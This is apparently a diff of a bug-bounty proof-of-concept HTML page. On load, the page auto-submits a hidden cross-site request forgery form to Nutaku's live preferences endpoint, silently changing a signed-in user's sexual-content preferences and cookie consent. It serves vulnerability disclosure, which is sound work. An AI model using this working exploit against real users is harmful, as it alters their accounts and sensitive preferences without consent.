@@ -1,18 +1,39 @@
 <!doctype html>
 <html lang="en">
-<head><meta charset="utf-8"><title>CSRF PoC for Intigriti report AYLO F4</title>
-<style>body{font:15px/1.5 system-ui,sans-serif;max-width:46em;margin:3em auto;padding:0 1em}
-code{background:#eee;padding:1px 4px}h1{font-size:1.25em}</style></head>
+<head><meta charset="utf-8"><title>CSRF proof of concept for an Intigriti report</title>
+<style>body{font:15px/1.6 system-ui,sans-serif;max-width:48em;margin:2.5em auto;padding:0 1em;color:#111}
+code{background:#eee;padding:1px 4px;border-radius:3px}h1{font-size:1.2em}
+.box{border:1px solid #ccc;padding:.8em 1em;border-radius:6px;margin:1em 0}
+iframe{width:100%;height:70px;border:1px solid #ddd;border-radius:6px}</style></head>
 <body>
-<h1>CSRF proof of concept, Intigriti report on the Nutaku preferences endpoint</h1>
+<h1>Cross site request forgery proof of concept</h1>
+
 <p>This page is the attacker site. It is served from <code>nguyenkhai98.github.io</code>, which has
-nothing to do with Nutaku. Loading it submits one hidden form to
-<code>https://www.nutaku.net/members/profile/edit/preferences/</code>.</p>
-<p>The form carries no CSRF token, because this page has no way to know one. The browser attaches
-the Nutaku session cookie by itself, and it sets <code>Origin</code> to this site.</p>
-<p>Open this page while signed in to Nutaku. Your cookie consent record changes to
-<em>Accept All Cookies</em> and the response <code>{"code":0}</code> appears.</p>
-<form id="f" method="POST" action="https://www.nutaku.net/members/profile/edit/preferences/">
+no relationship to Nutaku. It belongs to the researcher who filed the report.</p>
+
+<p>Open it in a browser that is signed in to Nutaku. On load it submits one hidden form to
+<code>https://www.nutaku.net/members/profile/edit/preferences/</code> carrying:</p>
+
+<pre><code>sexualPreferences[]=3&amp;cookieConsent[accept]=all</code></pre>
+
+<p>The form has no CSRF token, because this page has no way to learn one. The browser attaches the
+Nutaku session cookie and sets <code>Origin</code> to this site.</p>
+
+<div class="box">
+<strong>Response from Nutaku</strong> (the form targets the frame below, so this page stays put):
+<iframe name="sink" title="response"></iframe>
+<p><code>{"code":0}</code> means the write was accepted.</p>
+</div>
+
+<p><strong>Then check the result:</strong>
+<a href="https://www.nutaku.net/members/profile/edit/preferences/" target="_blank" rel="noopener">open the Nutaku preferences page</a>
+and look at "Content Preferences" and the cookie consent radio. In the page source, the four
+<code>prefs-hetero</code>, <code>prefs-lesbian</code>, <code>prefs-gay</code> and
+<code>prefs-trans</code> inputs show which flags survived.</p>
+
+<form id="f" method="POST" target="sink"
+      action="https://www.nutaku.net/members/profile/edit/preferences/">
+<input type="hidden" name="sexualPreferences[]" value="3">
 <input type="hidden" name="cookieConsent[accept]" value="all">
 </form>
 <script>document.getElementById('f').submit();</script>
